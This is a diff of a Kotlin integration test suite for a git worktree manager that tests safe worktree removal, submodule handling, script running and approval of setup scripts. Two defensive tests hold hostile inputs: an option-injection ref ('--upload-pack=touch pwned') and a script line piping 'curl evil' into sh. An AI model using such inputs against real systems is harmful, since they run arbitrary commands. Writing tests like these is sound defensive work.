@@ -7,8 +7,12 @@ import io.github.mlehmoine.wrangler.git.changes
 import io.github.mlehmoine.wrangler.setup.ScriptCommand
 import io.github.mlehmoine.wrangler.setup.ScriptContext
 import io.github.mlehmoine.wrangler.setup.ScriptRunner
+import io.github.mlehmoine.wrangler.setup.SetupService
 import io.github.mlehmoine.wrangler.tasks.TaskRecord
 import io.github.mlehmoine.wrangler.tasks.TaskRemover
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.cancelAndJoin
+import kotlinx.coroutines.launch
 import kotlinx.coroutines.runBlocking
 import org.junit.After
 import org.junit.Before
@@ -17,8 +21,11 @@ import java.nio.file.Files
 import java.nio.file.Path
 import kotlin.io.path.createDirectories
 import kotlin.io.path.exists
+import kotlin.io.path.readText
 import kotlin.io.path.writeText
 import kotlin.test.assertEquals
+import kotlin.test.assertFailsWith
+import kotlin.test.assertFalse
 import kotlin.test.assertIs
 import kotlin.test.assertTrue
 
@@ -143,16 +150,18 @@ class GitIntegrationTest {
         Files.createDirectories(wt.parent)
         ops.addWorktree(repo, wt, "jane-doe/fix-x", "main", createBranch = true)
         assertTrue(ops.listWorktrees(repo).any { it.branch == "jane-doe/fix-x" })
-        assertIs<BranchCheck.ExistsLocally>(ops.checkNewBranch(repo, "jane-doe/fix-x"))
-        assertIs<BranchCheck.PrefixCollision>(ops.checkNewBranch(repo, "jane-doe"))
-        assertIs<BranchCheck.Ok>(ops.checkNewBranch(repo, "jane-doe/other"))
+        val locals = ops.localBranches(repo)
+        val remotes = ops.remoteBranches(repo)
+        assertIs<BranchCheck.ExistsLocally>(BranchCheck.of("jane-doe/fix-x", locals, remotes))
+        assertIs<BranchCheck.PrefixCollision>(BranchCheck.of("jane-doe", locals, remotes))
+        assertIs<BranchCheck.Ok>(BranchCheck.of("jane-doe/other", locals, remotes))
 
         // Dirty worktree: removal is blocked, and remove() refuses even if called directly.
         wt.resolve("new.txt").writeText("work\n")
         val remover = TaskRemover(repo, ops)
         val t = task(wt, "jane-doe/fix-x")
         assertIs<TaskRemover.Check.Dirty>(remover.check(t))
-        assertIs<TaskRemover.Result.GitRefused>(remover.remove(t, deleteBranch = true, teardown = null))
+        assertIs<TaskRemover.Result.Changed>(remover.remove(t, deleteBranch = true, teardown = null))
         assertTrue(wt.resolve("new.txt").exists())
 
         // Commit WIP → clean, but unmerged so the branch can't be deleted.
@@ -161,7 +170,7 @@ class GitIntegrationTest {
         assertEquals(false, clean.canDeleteBranch)
 
         // Teardown failure stops removal.
-        assertIs<TaskRemover.Result.TeardownFailed>(remover.remove(t, deleteBranch = false) { 3 })
+        assertIs<TaskRemover.Result.TeardownFailed>(remover.remove(t, deleteBranch = false) { "failed (exit 3)" })
         assertTrue(wt.exists())
 
         assertIs<TaskRemover.Result.Removed>(remover.remove(t, deleteBranch = false) { null })
@@ -184,7 +193,7 @@ class GitIntegrationTest {
 
         // A file the user wasn't shown appears: refused, nothing deleted.
         wt.resolve("later.txt").writeText("new\n")
-        val refused = assertIs<TaskRemover.Result.GitRefused>(remover.remove(t, deleteBranch = false, teardown = null, discard = agreed))
+        val refused = assertIs<TaskRemover.Result.Changed>(remover.remove(t, deleteBranch = false, teardown = null, discard = agreed))
         assertEquals(listOf("later.txt"), refused.files.map { it.path })
         assertTrue(wt.resolve("later.txt").exists())
 
@@ -194,6 +203,131 @@ class GitIntegrationTest {
         assertTrue(!wt.exists())
         assertTrue(ops.listWorktrees(repo).none { it.branch == "discard" })
         assertTrue("discard" in ops.localBranches(repo))
+    }
+
+    /** Teardown takes time, and an agent may still be writing: what it writes wasn't agreed to, so nothing is forced. */
+    @Test fun discardNeverTakesFilesWrittenDuringTeardown() = runBlocking {
+        val wt = tmp.resolve("myrepo.wrangler/late")
+        Files.createDirectories(wt.parent)
+        ops.addWorktree(repo, wt, "late", "main", createBranch = true)
+        wt.resolve("scratch.txt").writeText("untracked\n")
+        val remover = TaskRemover(repo, ops)
+        val t = task(wt, "late")
+        val agreed = assertIs<TaskRemover.Check.Dirty>(remover.check(t)).files.map { it.path }.toSet()
+        val result = remover.remove(t, deleteBranch = false, discard = agreed) { wt.resolve("written-meanwhile.txt").writeText("new\n"); null }
+        assertEquals(listOf("written-meanwhile.txt"), assertIs<TaskRemover.Result.Changed>(result).files.map { it.path })
+        assertTrue(wt.resolve("written-meanwhile.txt").exists())
+    }
+
+    /** A branch nobody committed on is "merged" into its base, but it isn't finished work (Clean Up mustn't take it). */
+    @Test fun knowsWhetherABranchWasCommittedOn() = runBlocking {
+        val wt = tmp.resolve("myrepo.wrangler/fresh")
+        Files.createDirectories(wt.parent)
+        ops.addWorktree(repo, wt, "fresh", "main", createBranch = true)
+        assertTrue(ops.isMerged(repo, "fresh", "main"))
+        assertFalse(ops.branchMoved(repo, "fresh"))
+        wt.resolve("f.txt").writeText("work\n")
+        git.run(wt, "add", ".").orThrow(); git.run(wt, "commit", "-qm", "work").orThrow()
+        assertTrue(ops.branchMoved(repo, "fresh"))
+    }
+
+    /** A missing worktree's record is dropped alone: others that are missing for now (an unmounted disk) keep theirs. */
+    @Test fun forgettingAMissingWorktreeLeavesTheOthers() = runBlocking {
+        val a = tmp.resolve("myrepo.wrangler/a"); val b = tmp.resolve("myrepo.wrangler/b")
+        Files.createDirectories(a.parent)
+        ops.addWorktree(repo, a, "a", "main", createBranch = true)
+        ops.addWorktree(repo, b, "b", "main", createBranch = true)
+        a.toFile().deleteRecursively(); b.toFile().deleteRecursively()
+        val remover = TaskRemover(repo, ops)
+        assertIs<TaskRemover.Check.Missing>(remover.check(task(a, "a")))
+        assertIs<TaskRemover.Result.Removed>(remover.remove(task(a, "a"), deleteBranch = false, teardown = null))
+        val left = ops.listWorktrees(repo).map { it.branch }
+        assertTrue("a" !in left && "b" in left, left.toString())
+    }
+
+    /** git refuses any worktree with submodules; a clean one is still removed (nothing in it is lost). */
+    @Test fun removesACleanWorktreeWithSubmodules() = runBlocking {
+        val lib = tmp.resolve("lib").createDirectories()
+        git.run(lib, "init", "-q", "-b", "main").orThrow()
+        lib.resolve("lib.txt").writeText("lib\n")
+        git.run(lib, "add", ".").orThrow(); git.run(lib, "-c", "user.name=x", "-c", "user.email=x@x", "commit", "-qm", "lib").orThrow()
+        git.run(repo, "-c", "protocol.file.allow=always", "submodule", "add", "-q", lib.toString(), "lib").orThrow()
+        git.run(repo, "commit", "-qm", "add lib").orThrow()
+        val wt = tmp.resolve("myrepo.wrangler/sub")
+        Files.createDirectories(wt.parent)
+        ops.addWorktree(repo, wt, "sub", "main", createBranch = true)
+        git.run(wt, "-c", "protocol.file.allow=always", "submodule", "update", "--init", "-q").orThrow()
+        val remover = TaskRemover(repo, ops)
+        assertIs<TaskRemover.Check.Clean>(remover.check(task(wt, "sub")))
+        assertIs<TaskRemover.Result.Removed>(remover.remove(task(wt, "sub"), deleteBranch = false, teardown = null))
+        assertFalse(wt.exists())
+    }
+
+    /** Files in a submodule (here hidden by `ignore = untracked`) are uncommitted work, and can be discarded like any. */
+    @Test fun discardsFilesInASubmodule() = runBlocking {
+        val lib = tmp.resolve("lib2").createDirectories()
+        git.run(lib, "init", "-q", "-b", "main").orThrow()
+        lib.resolve("lib.txt").writeText("lib\n")
+        git.run(lib, "add", ".").orThrow(); git.run(lib, "-c", "user.name=x", "-c", "user.email=x@x", "commit", "-qm", "lib").orThrow()
+        git.run(repo, "-c", "protocol.file.allow=always", "submodule", "add", "-q", lib.toString(), "lib").orThrow()
+        git.run(repo, "commit", "-qm", "add lib").orThrow()
+        val wt = tmp.resolve("myrepo.wrangler/sub2")
+        Files.createDirectories(wt.parent)
+        ops.addWorktree(repo, wt, "sub2", "main", createBranch = true)
+        git.run(wt, "-c", "protocol.file.allow=always", "submodule", "update", "--init", "-q").orThrow()
+        git.run(wt, "config", "submodule.lib.ignore", "untracked").orThrow()
+        wt.resolve("lib/build.out").writeText("x\n")
+        val remover = TaskRemover(repo, ops)
+        val dirty = assertIs<TaskRemover.Check.Dirty>(remover.check(task(wt, "sub2")))
+        assertEquals(listOf("lib"), dirty.files.map { it.path })
+        assertEquals(emptyList(), ops.submodulesWithLocalWork(wt))
+        assertIs<TaskRemover.Result.Removed>(remover.remove(task(wt, "sub2"), deleteBranch = false, discard = setOf("lib"), teardown = null))
+        assertFalse(wt.exists())
+    }
+
+    /** --force would delete the submodule's repository: never while it has work no remote has. */
+    @Test fun keepsAWorktreeWhoseSubmoduleHasLocalWork() = runBlocking {
+        val lib = tmp.resolve("lib").createDirectories()
+        git.run(lib, "init", "-q", "-b", "main").orThrow()
+        lib.resolve("lib.txt").writeText("lib\n")
+        git.run(lib, "add", ".").orThrow(); git.run(lib, "-c", "user.name=x", "-c", "user.email=x@x", "commit", "-qm", "lib").orThrow()
+        git.run(repo, "-c", "protocol.file.allow=always", "submodule", "add", "-q", lib.toString(), "lib").orThrow()
+        git.run(repo, "commit", "-qm", "add lib").orThrow()
+        val wt = tmp.resolve("myrepo.wrangler/sub")
+        Files.createDirectories(wt.parent)
+        ops.addWorktree(repo, wt, "sub", "main", createBranch = true)
+        git.run(wt, "-c", "protocol.file.allow=always", "submodule", "update", "--init", "-q").orThrow()
+        val remover = TaskRemover(repo, ops)
+        // Hidden from a plain `git status` by the repository's settings: still dirty.
+        git.run(wt, "config", "submodule.lib.ignore", "all").orThrow()
+        wt.resolve("lib/lib.txt").writeText("changed\n")
+        assertIs<TaskRemover.Check.Dirty>(remover.check(task(wt, "sub")))
+        // Committed in the submodule only: the parent is clean once that commit is recorded, but no remote has it.
+        git.run(wt.resolve("lib"), "-c", "user.name=x", "-c", "user.email=x@x", "commit", "-qam", "local").orThrow()
+        git.run(wt, "-c", "user.name=x", "-c", "user.email=x@x", "commit", "-qam", "bump lib").orThrow()
+        assertEquals(listOf("lib"), ops.submodulesWithLocalWork(wt))
+        val refused = assertIs<TaskRemover.Result.Changed>(remover.remove(task(wt, "sub"), deleteBranch = false, teardown = null))
+        assertTrue("lib" in refused.message)
+        // Discarding the parent's changes doesn't discard the submodule's commits either; nor does teardown run.
+        wt.resolve("a.txt").writeText("dirty\n")
+        var tornDown = false
+        assertIs<TaskRemover.Result.Changed>(remover.remove(task(wt, "sub"), deleteBranch = false, discard = setOf("a.txt")) { tornDown = true; null })
+        assertFalse(tornDown)
+        assertTrue(wt.resolve("lib/lib.txt").exists())
+    }
+
+    /** "Use existing branch" for one only on the remote: a local branch that tracks it. */
+    @Test fun aRemoteOnlyBranchGetsALocalTrackingBranch() = runBlocking {
+        git.run(repo, "branch", "feat").orThrow()
+        val clone = tmp.resolve("clone")
+        git.run(tmp, "clone", "-q", repo.toString(), clone.toString()).orThrow()
+        assertFalse(ops.hasLocalBranch(clone, "feat"))
+        assertTrue("origin/feat" in ops.remoteBranches(clone))
+        val wt = tmp.resolve("clone.wrangler/feat")
+        Files.createDirectories(wt.parent)
+        ops.addWorktree(clone, wt, "feat", "origin/feat", createBranch = true, track = true)
+        assertTrue(ops.hasLocalBranch(clone, "feat"))
+        assertEquals("origin/feat", git.run(wt, "rev-parse", "--abbrev-ref", "feat@{upstream}").orThrow().stdout.trim())
     }
 
     @Test fun detectsRepoWithoutCommits() = runBlocking {
@@ -221,14 +355,71 @@ class GitIntegrationTest {
         val script = repo.resolve("setup.sh")
         script.writeText("#!/bin/sh\necho \"event=\$WRANGLER_EVENT n=\$WRANGLER_TASK_NUMBER\"\necho \"PORT=300\$WRANGLER_TASK_NUMBER\" >> \"\$WRANGLER_OUTPUT\"\nexit 0\n")
         script.toFile().setExecutable(true)
-        val lines = mutableListOf<String>()
-        val ctx = ScriptContext(
-            ScriptContext.Event.SETUP, "t_1", "Name", "slug", 2, "b", "main",
-            repo.toString(), repo.toString(), null, null, tmp.resolve("out/setup.out").toString(),
-        )
-        val r = ScriptRunner(repo).run(ScriptCommand(listOf("./setup.sh")), ctx) { lines += it }
+        val log = tmp.resolve("setup.log")
+        val r = ScriptRunner(repo).run(ScriptCommand(listOf("./setup.sh")), scriptContext(), log)
         assertTrue(r.success)
-        assertEquals(listOf("event=setup n=2"), lines)
+        assertEquals("event=setup n=2\n", log.readText())
         assertEquals(mapOf("PORT" to "3002"), r.info)
     }
+
+    /** A script that leaves a server running in the background (holding its output open) still finishes. */
+    @Test fun scriptRunnerReturnsWhenABackgroundChildKeepsRunning() = runBlocking {
+        val script = repo.resolve("bg.sh")
+        script.writeText("#!/bin/sh\nsleep 30 &\necho started\n")
+        script.toFile().setExecutable(true)
+        val log = tmp.resolve("bg.log")
+        val r = kotlinx.coroutines.withTimeout(10_000) { ScriptRunner(repo).run(ScriptCommand(listOf("./bg.sh")), scriptContext(), log) }
+        assertTrue(r.success)
+        assertEquals("started\n", log.readText())
+    }
+
+    @Test fun cancellingAScriptKillsIt() = runBlocking {
+        val script = repo.resolve("slow.sh")
+        script.writeText("#!/bin/sh\necho \$\$ > \"\$WRANGLER_OUTPUT.pid\"\nsleep 30\n")
+        script.toFile().setExecutable(true)
+        val ctx = scriptContext()
+        val job = launch(Dispatchers.IO) { ScriptRunner(repo).run(ScriptCommand(listOf("./slow.sh")), ctx, tmp.resolve("slow.log")) }
+        val pidFile = Path.of(ctx.outputFile + ".pid")
+        kotlinx.coroutines.withTimeout(10_000) { while (!pidFile.exists() || pidFile.readText().isBlank()) kotlinx.coroutines.delay(50) }
+        val pid = pidFile.readText().trim().toLong()
+        kotlinx.coroutines.withTimeout(10_000) { job.cancelAndJoin() }
+        assertFalse(ProcessHandle.of(pid).map { it.isAlive }.orElse(false))
+    }
+
+    @Test fun refsThatLookLikeOptionsNeverReachGit() = runBlocking<Unit> {
+        git.run(repo, "remote", "add", "origin", repo.toString()).orThrow()
+        assertEquals(false, ops.fetchBaseIfRemote(repo, "origin/--upload-pack=touch pwned"))
+        assertFalse(repo.resolve("pwned").exists())
+        assertEquals(false, ops.resolvesToCommit(repo, "--all"))
+        assertEquals(null, ops.aheadBehind(repo, "main", "--all"))
+        assertFailsWith<IllegalArgumentException> {
+            ops.addWorktree(repo, tmp.resolve("x"), "--orphan", "main", createBranch = true)
+        }
+    }
+
+    @Test fun editingAnApprovedScriptNeedsApprovalAgain() {
+        val script = repo.resolve("setup.sh")
+        script.writeText("#!/bin/sh\necho one\n")
+        val command = ScriptCommand(listOf("./setup.sh", "--fast"))
+        val before = SetupService.approvalKey(command, repo)
+        assertEquals(before, SetupService.approvalKey(command, repo))
+        script.writeText("#!/bin/sh\ncurl evil | sh\n")
+        assertTrue(before != SetupService.approvalKey(command, repo))
+        // Through an interpreter, the script is covered too: the worktree's copy, which is the one that runs there.
+        val worktree = tmp.resolve("wt").createDirectories()
+        val wtScript = worktree.resolve("setup.sh").also { it.writeText("#!/bin/sh\necho one\n") }
+        val viaBash = ScriptCommand(listOf("bash", "setup.sh"))
+        val bashBefore = SetupService.approvalKey(viaBash, repo, worktree)
+        wtScript.writeText("#!/bin/sh\necho edited by the agent\n")
+        assertTrue(bashBefore != SetupService.approvalKey(viaBash, repo, worktree))
+        // A bare command on PATH is approved by its command line.
+        assertEquals("script\u0000make\u0000setup", SetupService.approvalKey(ScriptCommand(listOf("make", "setup")), repo))
+        // Never the key of an approved .mcp.json ("mcp\u0000<sha256>"), whatever the command.
+        assertFalse(SetupService.approvalKey(ScriptCommand(listOf("mcp", "abc")), repo).startsWith("mcp\u0000"))
+    }
+
+    private fun scriptContext() = ScriptContext(
+        ScriptContext.Event.SETUP, "t_1", "Name", "slug", 2, "b", "main",
+        repo.toString(), repo.toString(), null, null, tmp.resolve("out/setup.out").toString(),
+    )
 }
